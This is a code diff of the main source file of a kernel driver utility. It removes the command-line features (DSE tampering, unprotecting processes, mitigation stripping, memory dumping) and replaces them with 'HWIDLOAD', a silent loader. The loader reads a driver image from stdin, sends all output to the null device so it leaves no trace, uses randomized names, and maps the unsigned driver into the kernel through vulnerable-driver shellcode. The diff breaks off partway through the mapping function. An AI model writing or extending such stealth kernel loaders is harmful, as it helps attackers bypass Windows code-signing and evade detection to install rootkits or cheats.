@@ -4,11 +4,15 @@
 *
 *  TITLE:       MAIN.CPP
 *
-*  VERSION:     1.50
+*  VERSION:     2.00
 *
-*  DATE:        22 Sep 2026
+*  DATE:        05 Dec 2026
 *
-*  Hamakaze main logic and entrypoint.
+*  Minimal stdin driver loader.
+*
+*  Reads a PE image from STD_INPUT_HANDLE, lays it out in user memory without
+*  touching the filesystem or the loader, then maps it with the selected KDU
+*  provider. No command line, no banner, no output unless HWIDLOAD_VERBOSE=1.
 *
 * THIS CODE AND INFORMATION IS PROVIDED "AS IS" WITHOUT WARRANTY OF
 * ANY KIND, EITHER EXPRESSED OR IMPLIED, INCLUDING BUT NOT LIMITED
@@ -19,963 +23,455 @@
 
 #include "global.h"
 
-//Indicates use of 5-level paging (LA57).
 BOOL g_UseLA57 = FALSE;
 
-#define CMD_PRV         L"-prv"
-#define CMD_MAP         L"-map"
-#define CMD_SCV         L"-scv"
-#define CMD_PS          L"-ps"
-#define CMD_PSE         L"-pse"
-#define CMD_PSW         L"-psw"
-#define CMD_PM          L"-pm"
-#define CMD_PM1         L"-pm1"
-#define CMD_PM2         L"-pm2"
-#define CMD_PHO         L"-pho"
-#define CMD_PHT         L"-pht"
-#define CMD_PHC         L"-phc"
-#define CMD_PHE         L"-phe"
-#define CMD_DMP         L"-dmp"
-#define CMD_DSE         L"-dse"
-#define CMD_LIST        L"-list"
-#define CMD_LISTCSV     L"-listcsv"
-#define CMD_SI          L"-diag"
-#define CMD_TEST        L"-test"
-#define CMD_RNG         L"-rng"
-
-#define CMD_DRVNAME     L"-drvn"
-#define CMD_DRVREG      L"-drvr"
-
-#define T_KDUUSAGE   "[?] No valid parameters combination specified or command is not recognized, see Usage for help\r\n"\
-                     "[?] Usage: kdu [Provider][Command]\r\n\n"\
-                     "Parameters: \r\n"\
-                     "kdu -list           - List available providers\r\n"\
-                     "kdu -listcsv [file] - List available providers in CSV format, optionally write to file\r\n"\
-                     "kdu -diag           - Run system diagnostic for troubleshooting\r\n"\
-                     "kdu -prv id         - Optional, sets provider id to be used with rest of commands, default 0\r\n"\
-                     "kdu -dmp pid        - Dump virtual memory of the given process\r\n"\
-                     "kdu -ps pid         - Disable ProtectedProcess for given pid\r\n"\
-                     "kdu -pse cmdline    - Launch program as PsProtectedSignerAntimalware-Light\r\n"\
-                     "kdu -psw cmdline    - Launch program as PsProtectedSignerWinTcb-Light\r\n"\
-                     "kdu -pm pid         - Overwrites Process MitigationsFlags1 and 2 with 0x0 for given pid\r\n"\
-                     "kdu -pm1 pid        - Overwrites Process MitigationsFlags1 with 0x0 for given pid\r\n"\
-                     "kdu -pm2 pid        - Overwrites Process MitigationsFlags2 with 0x0 for given pid\r\n"\
-                     "kdu -pho pid        - Open a Process Handle to the given pid, patches the handle to full access in case of stripping, sets inherit to true and starts a child process, powershell default\r\n"\
-                     "kdu -pht            - Also open all threads in the given pid, patches the handles to with full access, only with pho\r\n"\
-                     "kdu -phc cmdline    - The command line of the new child process that inherits the full access process handle, only with pho\r\n"\
-                     "kdu -phe ppllevel   - The ppl level of the new child process, (none) 0-6 (max), only with pho\r\n"\
-                     "kdu -dse value      - Write user defined value to the system DSE state flags\r\n"\
-                     "kdu -map filename   - Map driver to the kernel and execute it entry point, this command have dependencies listed below\r\n"\
-                     "-scv version        - Optional, select shellcode version, default 1\r\n"\
-                     "-drvn name          - Driver object name (only valid for shellcode version 3)\r\n"\
-                     "-drvr name          - Optional, driver registry key name (only valid for shellcode version 3)\r\n"
-
-#define T_PRNTDEFAULT   "%s\r\n"
+#define HWIDLOAD_MAX_IMAGE_SIZE     (128 * 1024 * 1024)
+#define HWIDLOAD_MAX_SECTIONS       96
 
 /*
-* KDUProcessDmpSwitch
+* HwlIsVerbose
 *
 * Purpose:
 *
-* Handle -dmp switch.
+* Check whether diagnostic output is requested.
 *
 */
-INT KDUProcessDmpSwitch(
-    _In_ ULONG HvciEnabled,
-    _In_ ULONG NtBuildNumber,
-    _In_ ULONG ProviderId,
-    _In_ HANDLE ProcessId)
+static BOOL HwlIsVerbose()
 {
-    INT retVal = 0;
-    KDU_CONTEXT* provContext;
+    WCHAR szValue[8];
 
-    provContext = KDUProviderCreate(ProviderId,
-        HvciEnabled,
-        NtBuildNumber,
-        KDU_SHELLCODE_NONE,
-        ActionTypeDumpProcess);
+    if (GetEnvironmentVariableW(L"HWIDLOAD_VERBOSE", szValue, RTL_NUMBER_OF(szValue)) == 0)
+        return FALSE;
 
-    if (provContext) {
-        retVal = KDUDumpProcessMemory(provContext, ProcessId);
-        KDUProviderRelease(provContext);
-    }
-
-    return retVal;
+    return (szValue[0] != L'0' && szValue[0] != 0);
 }
 
 /*
-* KDUProcessPSEObjectSwitch
+* HwlSilenceStdio
 *
 * Purpose:
 *
-* Handle -pse and -psw switch.
+* Redirect stdout/stderr to the null device. All provider and shellcode
+* diagnostics keep working but leave no trace in the console or in a pipe.
 *
 */
-INT KDUProcessPSEObjectSwitch(
-    _In_ ULONG HvciEnabled,
-    _In_ ULONG NtBuildNumber,
-    _In_ ULONG ProviderId,
-    _In_ LPWSTR CommandLine,
-    _In_ BOOL HighestSigner
-)
+static VOID HwlSilenceStdio()
 {
-    INT retVal = 0;
-    KDU_CONTEXT* provContext;
+    HANDLE hNull;
+    FILE* pFile = NULL;
 
-    provContext = KDUProviderCreate(ProviderId,
-        HvciEnabled,
-        NtBuildNumber,
-        KDU_SHELLCODE_NONE,
-        ActionTypeDKOM);
+    //
+    // Redirect the CRT streams as well: SetStdHandle alone does not update the
+    // already initialized stdout/stderr FILE objects.
+    //
+    freopen_s(&pFile, "NUL", "w", stdout);
+    freopen_s(&pFile, "NUL", "w", stderr);
 
-    if (provContext) {
-        retVal = KDURunCommandPPL(provContext, CommandLine, HighestSigner);
-        KDUProviderRelease(provContext);
+    hNull = CreateFileW(L"NUL",
+        GENERIC_WRITE,
+        FILE_SHARE_READ | FILE_SHARE_WRITE,
+        NULL,
+        OPEN_EXISTING,
+        0,
+        NULL);
+
+    if (hNull != INVALID_HANDLE_VALUE) {
+        SetStdHandle(STD_OUTPUT_HANDLE, hNull);
+        SetStdHandle(STD_ERROR_HANDLE, hNull);
     }
-
-    return retVal;
 }
 
 /*
-* KDUProcessPMObjectSwitch
+* HwlEnvUlong
 *
 * Purpose:
 *
-* Handle -pm(1,2) switches.
+* Read an unsigned integer environment variable.
 *
 */
-INT KDUProcessPMObjectSwitch(
-    _In_ ULONG HvciEnabled,
-    _In_ ULONG NtBuildNumber,
-    _In_ ULONG ProviderId,
-    _In_ ULONG_PTR ProcessId,
-	_In_ INT TargetedFlags
-)
+static ULONG HwlEnvUlong(
+    _In_ LPCWSTR Name,
+    _In_ ULONG DefaultValue)
 {
-    INT retVal = 0;
-    KDU_CONTEXT* provContext;
+    WCHAR szValue[32];
+    LPWSTR pEnd = NULL;
+    ULONG value;
 
-    provContext = KDUProviderCreate(ProviderId,
-        HvciEnabled,
-        NtBuildNumber,
-        KDU_SHELLCODE_NONE,
-        ActionTypeDKOM);
+    if (GetEnvironmentVariableW(Name, szValue, RTL_NUMBER_OF(szValue)) == 0)
+        return DefaultValue;
 
-    if (provContext) {
-        retVal = KDUUnmitigateProcess(provContext, ProcessId, PS_NO_MITIGATIONS, TargetedFlags); // TODO: parametrize mitigations
-        KDUProviderRelease(provContext);
-    }
+    value = wcstoul(szValue, &pEnd, 0);
+    if (pEnd == szValue)
+        return DefaultValue;
 
-    return retVal;
+    return value;
 }
 
 /*
-* KDUOpenProcessInheritHandle
+* HwlRandomString
 *
 * Purpose:
 *
-* Handle -pho switch.
+* Fill buffer with a random hexadecimal string.
 *
 */
-INT KDUOpenProcessInheritHandle(
-    _In_ ULONG HvciEnabled,
-    _In_ ULONG NtBuildNumber,
-    _In_ ULONG ProviderId,
-    _In_ ULONG_PTR TargetProcessId,
-    _In_ BOOL OpenThreads,
-    _In_ ULONG_PTR PPLLevel,
-    _In_ LPWSTR CommandLine
-)
+static VOID HwlRandomString(
+    _Out_writes_(cchBuffer) LPWSTR Buffer,
+    _In_ SIZE_T cchBuffer,
+    _In_ LPCWSTR Prefix)
 {
-    INT retVal = 0;
-    KDU_CONTEXT* provContext;
+    UCHAR randomBytes[8] = { 0 };
+    WCHAR szRandom[17];
+    ULONG i;
 
-    provContext = KDUProviderCreate(ProviderId,
-        HvciEnabled,
-        NtBuildNumber,
-        KDU_SHELLCODE_NONE,
-        ActionTypeOpenProcessHandle);
+    if (cchBuffer == 0)
+        return;
 
-    if (provContext) {
-        retVal = KDURunCommandInheritee(provContext, CommandLine, TargetProcessId, OpenThreads, PPLLevel);
-        KDUProviderRelease(provContext);
-    }
+    Buffer[0] = 0;
 
-    return retVal;
+    if (!supGenRandom(randomBytes, sizeof(randomBytes)))
+        return;
+
+    for (i = 0; i < sizeof(randomBytes); i++)
+        swprintf_s(&szRandom[i * 2], 3, L"%02X", randomBytes[i]);
+    szRandom[16] = 0;
+
+    StringCchPrintfW(Buffer, cchBuffer, L"%ws%ws", Prefix, szRandom);
 }
 
 /*
-* KDUProcessPSObjectSwitch
+* HwlReadStdin
 *
 * Purpose:
 *
-* Handle -ps switch.
+* Read the whole standard input stream into a heap buffer.
 *
 */
-INT KDUProcessPSObjectSwitch(
-    _In_ ULONG HvciEnabled,
-    _In_ ULONG NtBuildNumber,
-    _In_ ULONG ProviderId,
-    _In_ ULONG_PTR ProcessId
-)
+static BOOL HwlReadStdin(
+    _Out_ PBYTE* Data,
+    _Out_ PULONG DataSize)
 {
-    INT retVal = 0;
-    KDU_CONTEXT* provContext;
+    HANDLE hInput;
+    PBYTE buffer = NULL;
+    SIZE_T capacity = 0, length = 0;
+    DWORD bytesRead;
+    BOOL bResult = FALSE;
 
-    provContext = KDUProviderCreate(ProviderId,
-        HvciEnabled,
-        NtBuildNumber,
-        KDU_SHELLCODE_NONE,
-        ActionTypeDKOM);
+    *Data = NULL;
+    *DataSize = 0;
 
-    if (provContext) {
-        retVal = KDUUnprotectProcess(provContext, ProcessId);
-        KDUProviderRelease(provContext);
-    }
-
-    return retVal;
-}
-
-/*
-* KDUProcessDSEFixSwitch
-*
-* Purpose:
-*
-* Handle -dse switch.
-*
-*/
-INT KDUProcessDSEFixSwitch(
-    _In_ ULONG HvciEnabled,
-    _In_ ULONG NtBuildNumber,
-    _In_ ULONG ProviderId,
-    _In_ ULONG DSEValue
-)
-{
-    INT retVal = 0;
-    KDU_CONTEXT* provContext;
-    ULONG_PTR ciVarAddress;
-
-    provContext = KDUProviderCreate(ProviderId,
-        HvciEnabled,
-        NtBuildNumber,
-        KDU_SHELLCODE_NONE,
-        ActionTypeDSECorruption);
-
-    if (provContext) {
-
-        if (provContext->Provider->Callbacks.ControlDSE) {
-
-            ciVarAddress = KDUQueryCodeIntegrityVariableSymbol(NtBuildNumber);
-            if (ciVarAddress == 0) {
-                ciVarAddress = KDUQueryCodeIntegrityVariableAddress(NtBuildNumber);
-            }
-
-            if (ciVarAddress == 0) {
-
-                supPrintfEvent(kduEventError,
-                    "[!] Could not query system variable address, abort.\r\n");
-
-            }
-            else {
-
-                retVal = provContext->Provider->Callbacks.ControlDSE(provContext,
-                    DSEValue,
-                    ciVarAddress);
-
-            }
-
-        }
-        KDUProviderRelease(provContext);
-    }
-
-    return retVal;
-}
-
-/*
-* KDUProcessDrvMapSwitch
-*
-* Purpose:
-*
-* Handle -map switch.
-*
-*/
-INT KDUProcessDrvMapSwitch(
-    _In_ ULONG HvciEnabled,
-    _In_ ULONG NtBuildNumber,
-    _In_ ULONG ProviderId,
-    _In_ ULONG ShellVersion,
-    _In_ LPWSTR DriverFileName,
-    _In_opt_ LPWSTR DriverObjectName,
-    _In_opt_ LPWSTR DriverRegistryPath
-)
-{
-    INT retVal = 0;
-    KDU_CONTEXT* provContext;
-
-#ifdef _DEBUG
-    supPrintfEvent(kduEventError,
-        "[!] Debug Mode run, shellcode is unavailable, abort.\r\n");
-    return ERROR_INVALID_ENVIRONMENT;
-#endif
-
-    if (!RtlDoesFileExists_U(DriverFileName)) {
-
-        supPrintfEvent(kduEventError,
-            "[!] Input file cannot be found, abort.\r\n");
-
-        return 0;
-    }
-
-    printf_s("[*] Driver mapping using shellcode version: %lu\r\n", ShellVersion);
-
-    if (ShellVersion == KDU_SHELLCODE_V3) {
-
-        if (DriverObjectName == NULL) {
-
-            supPrintfEvent(kduEventError, "[!] Driver object name is required when working with this shellcode\r\n"\
-                "[?] Use the following commands to supply object name and optionally registry key name\r\n"\
-                "\t-drvn [ObjectName] and/or\r\n"\
-                "\t-drvr [ObjectKeyName]\r\n"\
-                "\te.g. kdu -scv 3 -drvn MyName -map MyDriver.sys\r\n"
-            );
-
-            return 0;
-        }
-        else {
-            printf_s("[+] Driver object name: \"%ws\"\r\n", DriverObjectName);
-        }
-
-        if (DriverRegistryPath) {
-            printf_s("[+] Registry key name: \"%ws\"\r\n", DriverRegistryPath);
-        }
-        else {
-            printf_s("[+] No driver registry key name specified, driver object name will be used instead\r\n");
-        }
-
-    }
-
-    PVOID pvImage = NULL;
-    NTSTATUS ntStatus = supLoadFileForMapping(DriverFileName, &pvImage);
-
-    if ((!NT_SUCCESS(ntStatus)) || (pvImage == NULL)) {
-        supShowHardError("[!] Error while loading input driver file", ntStatus);
-        return 0;
-    }
-    else {
-        printf_s("[+] Input driver file \"%ws\" loaded at 0x%p\r\n", DriverFileName, pvImage);
-
-        provContext = KDUProviderCreate(ProviderId,
-            HvciEnabled,
-            NtBuildNumber,
-            ShellVersion,
-            ActionTypeMapDriver);
-
-        if (provContext) {
-
-            if (ShellVersion == KDU_SHELLCODE_V3) {
-
-                if (DriverObjectName) {
-                    ScCreateFixedUnicodeString(&provContext->DriverObjectName,
-                        DriverObjectName);
-
-                }
-
-                //
-                // Registry path name is optional.
-                // If not specified we will assume its the same name as driver object.
-                //
-                if (DriverRegistryPath) {
-                    ScCreateFixedUnicodeString(&provContext->DriverRegistryPath,
-                        DriverRegistryPath);
-                }
-
-            }
-
-            retVal = provContext->Provider->Callbacks.MapDriver(provContext, pvImage);
-            KDUProviderRelease(provContext);
-        }
-
-        LdrUnloadDll(pvImage);
-    }
-
-    return retVal;
-}
-
-/*
-* KDUProcessCommandLine
-*
-* Purpose:
-*
-* Parse command line and do stuff.
-*
-*/
-INT KDUProcessCommandLine(
-    _In_ ULONG HvciEnabled,
-    _In_ ULONG NtBuildNumber
-)
-{
-    INT         retVal = 0;
-    ULONG       providerId = KDU_PROVIDER_DEFAULT, dseValue = 0, paramLength = 0, shellVersion;
-    ULONG_PTR   processId;
-    LPWSTR      lpParam1, lpParam2;
-    WCHAR       szParameter[MAX_PATH], szExtraParameter[MAX_PATH];
-
-    FUNCTION_ENTER_MSG(__FUNCTION__);
-
-    RtlSecureZeroMemory(szParameter, sizeof(szParameter));
-    RtlSecureZeroMemory(szExtraParameter, sizeof(szExtraParameter));
+    hInput = GetStdHandle(STD_INPUT_HANDLE);
+    if (hInput == NULL || hInput == INVALID_HANDLE_VALUE)
+        return FALSE;
 
     do {
 
-#ifdef _DEBUG
+        if (length == capacity) {
 
-        //
-        // Test switches, never used/present in the release build.
-        //
+            SIZE_T newCapacity;
+            PBYTE newBuffer;
 
-        if (supGetCommandLineOption(CMD_TEST,
-            FALSE,
-            NULL,
-            0,
-            NULL))
-        {
-            KDUTest();
-            retVal = 1;
+            newCapacity = (capacity == 0) ? 0x100000 : capacity * 2;
+            if (newCapacity > HWIDLOAD_MAX_IMAGE_SIZE)
+                break;
+
+            newBuffer = (PBYTE)supHeapAlloc(newCapacity);
+            if (newBuffer == NULL)
+                break;
+
+            if (buffer) {
+                RtlCopyMemory(newBuffer, buffer, length);
+                RtlSecureZeroMemory(buffer, capacity);
+                supHeapFree(buffer);
+            }
+
+            buffer = newBuffer;
+            capacity = newCapacity;
+        }
+
+        if (!ReadFile(hInput, buffer + length, (DWORD)(capacity - length), &bytesRead, NULL)) {
+            if (GetLastError() == ERROR_BROKEN_PIPE && length != 0)
+                bResult = TRUE;
             break;
         }
 
-        if (supGetCommandLineOption(CMD_RNG,
-            FALSE,
-            NULL,
-            0,
-            NULL))
-        {
-            DWORD dwKey = 0;
-            if (supGenRandom((PBYTE)&dwKey, sizeof(DWORD))) {
-                printf_s("[+] RNG: %lu\r\n", dwKey);
-            }
-            else {
-                printf_s("[!] RNG failed\r\n");
-            }
-            retVal = 1;
+        if (bytesRead == 0) {
+            bResult = (length != 0);
             break;
         }
 
-#endif
-        //
-        // List providers.
-        //
-        if (supGetCommandLineOption(CMD_LIST,
-            FALSE,
-            NULL,
-            0,
-            NULL))
-        {
-            KDUProvList();
-            retVal = 1;
-            break;
-        }
+        length += bytesRead;
 
-        //
-        // List providers in CSV format.
-        //
-        if (supGetCommandLineOption(CMD_LISTCSV,
-            TRUE,
-            szParameter,
-            RTL_NUMBER_OF(szParameter),
-            &paramLength))
-        {
-            lpParam1 = (paramLength != 0) ? szParameter : (LPWSTR)TEXT("output.txt");
+    } while (TRUE);
 
-            if (!KDUProvListCsv(lpParam1)) {
-                supShowWin32Error("[!] Cannot generate providers CSV", GetLastError());
-                retVal = 0;
-            }
-            else {
-                printf_s("[+] CSV file %S generated\r\n", lpParam1);
-                retVal = 1;
-            }
+    if (!bResult) {
+        if (buffer)
+            supHeapFree(buffer);
+        return FALSE;
+    }
 
-            break;
-        }
-
-        //
-        // List system information
-        //
-        if (supGetCommandLineOption(CMD_SI,
-            FALSE,
-            NULL,
-            0,
-            NULL))
-        {
-            KDUDiagStart();
-            retVal = 1;
-            break;
-        }
-
-        //
-        // Select CVE provider.
-        //
-        if (supGetCommandLineOption(CMD_PRV,
-            TRUE,
-            szParameter,
-            RTL_NUMBER_OF(szParameter),
-            NULL))
-        {
-            providerId = _strtoul(szParameter);
-            printf_s("[+] Selected provider: %lu\r\n", providerId);
-        }
-
-        //
-        // Mutually exclusive commands.
-        // -dse -map -ps
-        //
-
-        //
-        // Check if -dse specified.
-        //
-        if (supGetCommandLineOption(CMD_DSE,
-            TRUE,
-            szParameter,
-            RTL_NUMBER_OF(szParameter),
-            NULL))
-        {
-            dseValue = _strtoul(szParameter);
-            retVal = KDUProcessDSEFixSwitch(HvciEnabled,
-                NtBuildNumber,
-                providerId,
-                dseValue);
-        }
-        else
-
-            //
-            // Check if -map specified.
-            //
-            if (supGetCommandLineOption(CMD_MAP,
-                TRUE,
-                szParameter,
-                RTL_NUMBER_OF(szParameter),
-                &paramLength))
-            {
-                if (paramLength == 0) {
-
-                    supPrintfEvent(kduEventError,
-                        "[!] Input file not specified\r\n");
-
-                }
-                else {
-
-                    //
-                    // Shell selection, -scv switch.
-                    //
-                    shellVersion = KDU_SHELLCODE_V1;
-
-                    if (supGetCommandLineOption(CMD_SCV,
-                        TRUE,
-                        szExtraParameter,
-                        RTL_NUMBER_OF(szExtraParameter),
-                        NULL))
-                    {
-                        shellVersion = _strtoul(szExtraParameter);
-                        if (shellVersion == 0 || shellVersion > KDU_SHELLCODE_VMAX) {
-
-                            supPrintfEvent(kduEventError,
-                                "[!] Unrecognized shellcode version %lu, default will be used (%lu)\r\n",
-                                shellVersion,
-                                KDU_SHELLCODE_V1);
-
-                            shellVersion = KDU_SHELLCODE_V1;
-                        }
-                    }
-
-                    WCHAR szDriverName[MAX_PATH], szDriverRegPath[MAX_PATH];
-
-                    //
-                    // Process extra DRVN/DRVR commands if present.
-                    //
-                    RtlSecureZeroMemory(szDriverName, sizeof(szDriverName));
-                    paramLength = 0;
-                    supGetCommandLineOption(CMD_DRVNAME,
-                        TRUE,
-                        szDriverName,
-                        RTL_NUMBER_OF(szDriverName),
-                        &paramLength);
-
-                    lpParam1 = (paramLength != 0) ? szDriverName : NULL;
-
-                    RtlSecureZeroMemory(szDriverRegPath, sizeof(szDriverRegPath));
-                    paramLength = 0;
-                    supGetCommandLineOption(CMD_DRVREG,
-                        TRUE,
-                        szDriverRegPath,
-                        RTL_NUMBER_OF(szDriverRegPath),
-                        &paramLength);
-
-                    lpParam2 = (paramLength != 0) ? szDriverRegPath : NULL;
-
-                    retVal = KDUProcessDrvMapSwitch(HvciEnabled,
-                        NtBuildNumber,
-                        providerId,
-                        shellVersion,
-                        szParameter,
-                        lpParam1,
-                        lpParam2);
-
-                }
-            }
-
-            else
-
-                //
-                // Check if -ps specified.
-                //
-                if (supGetCommandLineOption(CMD_PS,
-                    TRUE,
-                    szParameter,
-                    RTL_NUMBER_OF(szParameter),
-                    NULL))
-                {
-                    processId = strtou64(szParameter);
-
-                    retVal = KDUProcessPSObjectSwitch(HvciEnabled,
-                        NtBuildNumber,
-                        providerId,
-                        processId);
-                }
-
-                else if (supGetCommandLineOption(CMD_PM,
-                    TRUE,
-                    szParameter,
-                    RTL_NUMBER_OF(szParameter),
-                    NULL))
-                {
-                    processId = strtou64(szParameter);
-
-                    retVal = KDUProcessPMObjectSwitch(HvciEnabled,
-                        NtBuildNumber,
-                        providerId,
-                        processId,
-                        PS_MITIGATION_FLAGS1 | PS_MITIGATION_FLAGS2);
-                }
-
-                else if (supGetCommandLineOption(CMD_PM1,
-                    TRUE,
-                    szParameter,
-                    RTL_NUMBER_OF(szParameter),
-                    NULL))
-                {
-                    processId = strtou64(szParameter);
-
-                    retVal = KDUProcessPMObjectSwitch(HvciEnabled,
-                        NtBuildNumber,
-                        providerId,
-                        processId,
-                        PS_MITIGATION_FLAGS1);
-                }
-
-                else if (supGetCommandLineOption(CMD_PM2,
-                    TRUE,
-                    szParameter,
-                    RTL_NUMBER_OF(szParameter),
-                    NULL))
-                {
-                    processId = strtou64(szParameter);
-
-                    retVal = KDUProcessPMObjectSwitch(HvciEnabled,
-                        NtBuildNumber,
-                        providerId,
-                        processId,
-                        PS_MITIGATION_FLAGS2);
-                }
-
-                else if (supGetCommandLineOption(CMD_PSE,
-                    TRUE,
-                    szParameter,
-                    RTL_NUMBER_OF(szParameter),
-                    NULL))
-                {
-                    retVal = KDUProcessPSEObjectSwitch(HvciEnabled,
-                        NtBuildNumber,
-                        providerId,
-                        szParameter,
-                        FALSE);
-                }
-
-                else if (supGetCommandLineOption(CMD_PSW,
-                    TRUE,
-                    szParameter,
-                    RTL_NUMBER_OF(szParameter),
-                    NULL))
-                {
-                    retVal = KDUProcessPSEObjectSwitch(HvciEnabled,
-                        NtBuildNumber,
-                        providerId,
-                        szParameter,
-                        TRUE);
-                }
-
-                else if (supGetCommandLineOption(CMD_PHO,
-                    TRUE,
-                    szParameter,
-                    RTL_NUMBER_OF(szParameter),
-                    NULL))
-                {
-                    processId = strtou64(szParameter);
-
-                    WCHAR szCmdLine[MAX_PATH] = { 0 };
-                    _strcpy(szCmdLine, POWERSHELL_EXE); // default command line
-
-                    ULONG_PTR level = 0;
-					BOOL openThreads = FALSE;
-
-                    if (supGetCommandLineOption(CMD_PHT,
-                        FALSE,
-                        NULL,
-                        0,
-                        NULL))
-                    {
-                        openThreads = TRUE;
-                    }
-
-                    if (supGetCommandLineOption(CMD_PHC,
-                        TRUE,
-                        szParameter,
-                        RTL_NUMBER_OF(szParameter),
-                        NULL))
-                    {
-                        _strcpy(szCmdLine, szParameter);
-                    }
-
-                    if (supGetCommandLineOption(CMD_PHE,
-                        TRUE,
-                        szParameter,
-                        RTL_NUMBER_OF(szParameter),
-                        NULL))
-                    {
-                        level = strtou64(szParameter);
-                        if (level > 8) {
-                            supPrintfEvent(kduEventError,
-                                "[!] Unsupported PPL level for Open Process Handle\r\n");
-                            return 1;
-                        }
-                    }
-
-                    retVal = KDUOpenProcessInheritHandle(HvciEnabled,
-                        NtBuildNumber,
-                        providerId,
-                        processId,
-                        openThreads,
-                        level,
-                        szCmdLine);
-                }
-
-                else if (supGetCommandLineOption(CMD_DMP,
-                    TRUE,
-                    szParameter,
-                    RTL_NUMBER_OF(szParameter),
-                    NULL))
-                {
-                    processId = strtou64(szParameter);
-
-                    retVal = KDUProcessDmpSwitch(HvciEnabled,
-                        NtBuildNumber,
-                        providerId,
-                        (HANDLE)processId);
-                }
-
-                else {
-                    //
-                    // Nothing set, show help.
-                    //
-                    printf_s(T_PRNTDEFAULT, T_KDUUSAGE);
-                }
-
-    } while (FALSE);
-
-    FUNCTION_LEAVE_MSG(__FUNCTION__);
-
-    return retVal;
+    *Data = buffer;
+    *DataSize = (ULONG)length;
+    return TRUE;
 }
 
 /*
-* KDUMain
+* HwlMapImage
 *
 * Purpose:
 *
-* KDU main.
+* Build a section-aligned image in private memory. No loader, no file mapping,
+* no disk I/O and no user-mode imports are resolved here: the kernel shellcode
+* consumes the raw image and relocates/resolves it itself.
 *
 */
-int KDUMain()
+static PVOID HwlMapImage(
+    _In_reads_bytes_(DataSize) const PBYTE Data,
+    _In_ ULONG DataSize,
+    _Out_ PULONG MappedSize)
 {
-    INT iResult = 0;
-    BOOLEAN bVBSRunning;
-    BOOLEAN bHVCIRunning;
-    BOOLEAN bHVCIStrict;
-    BOOLEAN bSecureBoot;
-    OSVERSIONINFO osv;
-    CHAR szVersion[100];
+    PIMAGE_DOS_HEADER dosHeader;
+    PIMAGE_NT_HEADERS ntHeaders;
+    PIMAGE_SECTION_HEADER section;
+    PBYTE imageBase;
+    ULONG sizeOfImage, sizeOfHeaders, i;
 
-#ifdef _DEBUG
-    supPrintfEvent(kduEventWarning, "[!] Debug Mode Run, several features (like a shellcode proper generation) will be unavailable\r\n");
-#endif
+    *MappedSize = 0;
 
-    FUNCTION_ENTER_MSG(__FUNCTION__);
+    if (DataSize < sizeof(IMAGE_DOS_HEADER))
+        return NULL;
 
-    do {
+    dosHeader = (PIMAGE_DOS_HEADER)Data;
+    if (dosHeader->e_magic != IMAGE_DOS_SIGNATURE)
+        return NULL;
 
-        CHAR vendorString[0x20];
+    if (dosHeader->e_lfanew <= 0 ||
+        (ULONG)dosHeader->e_lfanew + sizeof(IMAGE_NT_HEADERS) > DataSize)
+    {
+        return NULL;
+    }
 
-        RtlFillMemory(vendorString, sizeof(vendorString), 0);
-        GET_CPU_VENDOR_STRING(vendorString);
-        printf_s("[*] CPU vendor string: %s\r\n", vendorString);
+    ntHeaders = (PIMAGE_NT_HEADERS)(Data + dosHeader->e_lfanew);
+    if (ntHeaders->Signature != IMAGE_NT_SIGNATURE)
+        return NULL;
 
-        g_UseLA57 = supIsLA57Enabled();
-        if (g_UseLA57) {
-            printf_s("[*] LA57 enabled\r\n");
+    if (ntHeaders->FileHeader.Machine != IMAGE_FILE_MACHINE_AMD64)
+        return NULL;
+
+    if (ntHeaders->OptionalHeader.Magic != IMAGE_NT_OPTIONAL_HDR64_MAGIC)
+        return NULL;
+
+    if (ntHeaders->FileHeader.NumberOfSections == 0 ||
+        ntHeaders->FileHeader.NumberOfSections > HWIDLOAD_MAX_SECTIONS)
+    {
+        return NULL;
+    }
+
+    sizeOfImage = ntHeaders->OptionalHeader.SizeOfImage;
+    sizeOfHeaders = ntHeaders->OptionalHeader.SizeOfHeaders;
+
+    if (sizeOfImage == 0 ||
+        sizeOfImage > HWIDLOAD_MAX_IMAGE_SIZE ||
+        sizeOfHeaders > sizeOfImage)
+    {
+        return NULL;
+    }
+
+    if (ntHeaders->OptionalHeader.AddressOfEntryPoint >= sizeOfImage)
+        return NULL;
+
+    imageBase = (PBYTE)VirtualAlloc(NULL,
+        sizeOfImage,
+        MEM_RESERVE | MEM_COMMIT,
+        PAGE_READWRITE);
+
+    if (imageBase == NULL)
+        return NULL;
+
+    RtlCopyMemory(imageBase, Data, min(sizeOfHeaders, DataSize));
+
+    section = IMAGE_FIRST_SECTION(ntHeaders);
+    for (i = 0; i < ntHeaders->FileHeader.NumberOfSections; i++, section++) {
+
+        ULONG virtualAddress = section->VirtualAddress;
+        ULONG sizeOfRawData = section->SizeOfRawData;
+        ULONG pointerToRawData = section->PointerToRawData;
+
+        if (virtualAddress >= sizeOfImage)
+            break;
+
+        if (sizeOfRawData > sizeOfImage - virtualAddress)
+            sizeOfRawData = sizeOfImage - virtualAddress;
+
+        if (sizeOfRawData == 0)
+            continue;
+
+        if (pointerToRawData > DataSize ||
+            sizeOfRawData > DataSize - pointerToRawData)
+        {
+            break;
         }
+
+        RtlCopyMemory(imageBase + virtualAddress,
+            Data + pointerToRawData,
+            sizeOfRawData);
+    }
+
+    *MappedSize = sizeOfImage;
+    return imageBase;
+}
+
+/*
+* HwlFreeImage
+*
+* Purpose:
+*
+* Wipe the user-mode copy of the driver before releasing it.
+*
+*/
+static VOID HwlFreeImage(
+    _In_opt_ PVOID ImageBase,
+    _In_ ULONG ImageSize)
+{
+    if (ImageBase == NULL)
+        return;
+
+    if (ImageSize != 0)
+        RtlSecureZeroMemory(ImageBase, ImageSize);
+
+    VirtualFree(ImageBase, 0, MEM_RELEASE);
+}
+
+/*
+* HwlMapDriver
+*
+* Purpose:
+*
+* Read, map and execute the input driver.
+*
+*/
+static INT HwlMapDriver()
+{
+    PBYTE imageData = NULL;
+    ULONG imageDataSize = 0;
+    ULONG imageSize = 0;
+    PVOID imageBase;
+    ULONG providerId, shellVersion, hvciEnabled, ntBuildNumber;
+    PKDU_CONTEXT provContext;
+    BOOL bMapped;
+
+    if (!HwlReadStdin(&imageData, &imageDataSize))
+        return 2;
+
+    imageBase = HwlMapImage(imageData, imageDataSize, &imageSize);
+    RtlSecureZeroMemory(imageData, imageDataSize);
+    supHeapFree(imageData);
+
+    if (imageBase == NULL)
+        return 3;
+
+    if (!ntsupUserIsFullAdmin()) {
+        HwlFreeImage(imageBase, imageSize);
+        return 4;
+    }
+
+    g_UseLA57 = supIsLA57Enabled();
+
+    ntBuildNumber = 0;
+    {
+        OSVERSIONINFO osv;
 
         RtlSecureZeroMemory(&osv, sizeof(osv));
         osv.dwOSVersionInfoSize = sizeof(osv);
